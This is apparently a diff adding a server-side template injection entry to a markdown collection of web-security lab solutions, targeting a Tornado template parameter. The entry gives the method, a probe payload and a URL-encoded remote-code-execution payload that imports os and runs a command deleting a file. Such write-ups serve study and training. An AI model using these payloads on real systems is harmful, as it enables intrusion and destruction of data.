@@ -633,3 +633,23 @@ if (csrf) {
 ```
 
 ---
+
+## Server-side template injection
+
+### Basic server-side template injection (code context)
+
+**Methodology:** The `blog-post-author-display` parameter is injected into a Tornado template in code context (`user.name`). Break out of the expression with `}}`, then inject Tornado/Python syntax to import `os` and run a system command (URL-encode when sending).
+
+**Payload(s):**
+
+Probe (code-context SSTI → name shows `49}}`):
+```
+blog-post-author-display=user.name}}{{7*7}}
+```
+
+RCE (URL-encoded):
+```
+blog-post-author-display=user.name}}{%25+import+os+%25}{{os.system('rm%20/home/carlos/morale.txt')
+```
+
+---
